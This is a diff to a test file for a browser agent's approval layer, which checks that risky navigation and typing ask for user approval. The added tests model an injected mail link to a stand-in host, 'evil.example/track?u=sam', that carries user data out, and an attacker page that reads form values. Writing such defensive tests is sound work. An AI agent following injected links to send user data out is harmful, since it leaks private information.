@@ -70,12 +70,13 @@ const PAGE = "https://mail.test/inbox";
 const LINK = "https://shop.test/mugs?id=7";
 const onPage = (links = [LINK], url = PAGE) => ({ observe: async () => ({ obs: { kind: "full", text: "Elements:\n[2] link \"Mugs\"", snapshot: { url, els: [], links } }, host: new URL(url).host }) });
 
-test("navigate and tab open to an exact href on the page, or a URL in the goal, run without a card", async () => {
-  const href = await run([[{ tool: "navigate", url: LINK }]], onPage());
+const SAME = "https://mail.test/mugs?id=7";
+test("navigate and tab open to an exact same-origin href on the page, or a URL in the goal, run without a card", async () => {
+  const href = await run([[{ tool: "navigate", url: SAME }]], onPage([SAME]));
   assert.equal(href.approvals.length, 0);
-  assert.deepEqual(href.navs, [LINK]);
+  assert.deepEqual(href.navs, [SAME]);
   // URL normalisation: scheme and host case, default port.
-  const norm = await run([[{ tool: "tab", op: "open", url: "HTTPS://Shop.TEST:443/mugs?id=7" }]], onPage());
+  const norm = await run([[{ tool: "tab", op: "open", url: "HTTPS://Mail.TEST:443/mugs?id=7" }]], onPage([SAME]));
   assert.equal(norm.approvals.length, 0);
   assert.equal(norm.tabs.length, 1);
   const { d, log } = driver(onPage([]));
@@ -86,8 +87,8 @@ test("navigate and tab open to an exact href on the page, or a URL in the goal, 
 });
 
 test("an href or goal URL with an added query or fragment, or a different path, asks with the full URL", async () => {
-  for (const url of [`${LINK}&d=739-201`, `${LINK}#739-201`, "https://shop.test/mugs?id=8", "https://shop.test/mugs"]) {
-    const log = await run([[{ tool: "navigate", url }]], onPage());
+  for (const url of [`${SAME}&d=739-201`, `${SAME}#739-201`, "https://mail.test/mugs?id=8", "https://mail.test/mugs"]) {
+    const log = await run([[{ tool: "navigate", url }]], onPage([SAME]));
     assert.equal(log.approvals.length, 1, url);
     assert.ok(log.approvals[0].text.includes(url), log.approvals[0].text);
     assert.deepEqual(log.navs, [], url);
@@ -118,6 +119,45 @@ test("a click on a page of another origin than the task's first one asks; a same
   assert.equal(away.approvals.length, 1);
   assert.ok(away.approvals[0].text.includes("other.test"), away.approvals[0].text);
   assert.equal(away.acts.length, 0);
+});
+
+// Round 4, item 1: an exact page link to another origin can still carry data out (the page wrote the link).
+const MAIL_EVIL = "https://evil.example/track?u=sam";
+test("navigate or tab open to an exact page link on another origin asks, with the full URL", async () => {
+  for (const a of [{ tool: "navigate", url: MAIL_EVIL }, { tool: "tab", op: "open", url: MAIL_EVIL }]) {
+    const log = await run([[a]], onPage([MAIL_EVIL]));
+    assert.equal(log.approvals.length, 1, a.tool);
+    assert.ok(log.approvals[0].text.includes(MAIL_EVIL), log.approvals[0].text);
+    assert.match(log.approvals[0].text, /mail\.test/);
+    assert.deepEqual([...log.navs, ...log.tabs], [], a.tool);
+  }
+});
+
+test("injected mail links to evil.example: navigate asks, then hover, scroll to a ref and every press there ask", async () => {
+  // The mail on mail.test links to evil.example; the model opens it. Approve the navigate only.
+  let n = 0;
+  const pages = { observe: async () => onPage([MAIL_EVIL], n++ === 0 ? PAGE : MAIL_EVIL).observe() };
+  const asked = [];
+  const classify = async (a) => (a.tool === "press" ? { scope: "read", why: "a key press", fingerprint: "input||Q|", ref: 3 } : { scope: "read", why: "looks only", fingerprint: "a||Out|" });
+  const log = await run([
+    [{ tool: "navigate", url: MAIL_EVIL }],
+    [{ tool: "hover", ref: 2 }, { tool: "scroll", ref: 2 }, { tool: "press", key: "ArrowDown" }, { tool: "press", key: "ArrowUp", ref: 3 }, { tool: "press", key: "Enter" }, { tool: "scroll", dir: "down" }],
+  ], { ...pages, classify, approve: async (a) => { asked.push(a); return a.action.tool === "navigate"; } });
+  assert.deepEqual(asked.map((a) => a.action.tool), ["navigate", "hover", "scroll", "press", "press", "press"]);
+  assert.deepEqual(log.navs, [MAIL_EVIL]);
+  for (const a of asked.slice(1)) assert.match(a.text, /evil\.example/, a.text);
+  // The arrow key is bound to the element that had focus, so it lands there after the approval.
+  assert.equal(asked[3].action.ref, 3);
+  // Only the scroll by direction ran: it names no element.
+  assert.deepEqual(log.acts.map((a) => a.tool), ["scroll"]);
+  assert.equal(log.acts[0].dir, "down");
+});
+
+test("hover, scroll to a ref and arrow keys on the first origin run without a card", async () => {
+  const classify = async () => ({ scope: "read", why: "a key press", fingerprint: "a||Out|" });
+  const log = await run([[{ tool: "hover", ref: 2 }, { tool: "scroll", ref: 2 }, { tool: "press", key: "ArrowDown" }]], { ...onPage([]), classify });
+  assert.equal(log.approvals.length, 0);
+  assert.deepEqual(log.acts.map((a) => a.tool), ["hover", "scroll", "press"]);
 });
 
 test("a click that leaves the site always asks (the task is tainted from the start)", async () => {
@@ -355,7 +395,9 @@ test("typing goal text with Enter still asks", async () => {
   assert.equal(log.acts.length, 0);
 });
 
-test("saved facts, custom instructions and saved details count as user text", async () => {
+// Round 4, item 2: only the goal counts. Facts, instructions and saved details still ask:
+// the starting origin can be an attacker page that reads field values as they fill.
+test("text from saved facts, custom instructions or saved details asks; only goal text runs", async () => {
   const memory = memoryMemories();
   await memory.remember("My phone number is +1 555 0100.");
   const opts = { memory, instructions: "Ship to 1 Main St, Springfield.", profile: "Name: Sam Rivera\nEmail: sam@example.com" };
@@ -363,14 +405,16 @@ test("saved facts, custom instructions and saved details count as user text", as
     { tool: "type", ref: 1, text: "+1 555 0100" },
     { tool: "type", ref: 1, text: "1 Main St, Springfield" },
     { tool: "type", ref: 1, text: "sam@example.com" },
-    { tool: "type", ref: 1, text: "mallory@evil.example" },
+    { tool: "type", ref: 1, text: "Table for two" },
   ]];
-  const log = await runAs("Book the table", turns, { opts });
-  assert.deepEqual(log.acts.map((a) => a.text), ["+1 555 0100", "1 Main St, Springfield", "sam@example.com"]);
-  assert.equal(log.approvals.length, 1);
-  assert.ok(log.approvals[0].text.includes("mallory@evil.example"));
+  const log = await runAs("Book the table: Table for two", turns, { opts });
+  assert.deepEqual(log.acts.map((a) => a.text), ["Table for two"]);
+  assert.equal(log.approvals.length, 3);
+  for (const [i, t] of ["+1 555 0100", "1 Main St, Springfield", "sam@example.com"].entries()) assert.ok(log.approvals[i].text.includes(t), log.approvals[i].text);
+  // A select named only in the saved details asks too.
+  const picked = await runAs("Pick my topic", [[{ tool: "select", ref: 1, option: "Plans" }]], { opts: { profile: "Topic: Plans" } });
+  assert.equal(picked.approvals.length, 1);
 });
-
 test("select runs when the picked option's label is in the goal, and asks otherwise", async () => {
   const named = await runAs("Pick the Plans topic", [[{ tool: "select", ref: 1, option: "Plans" }]]);
   assert.equal(named.approvals.length, 0);
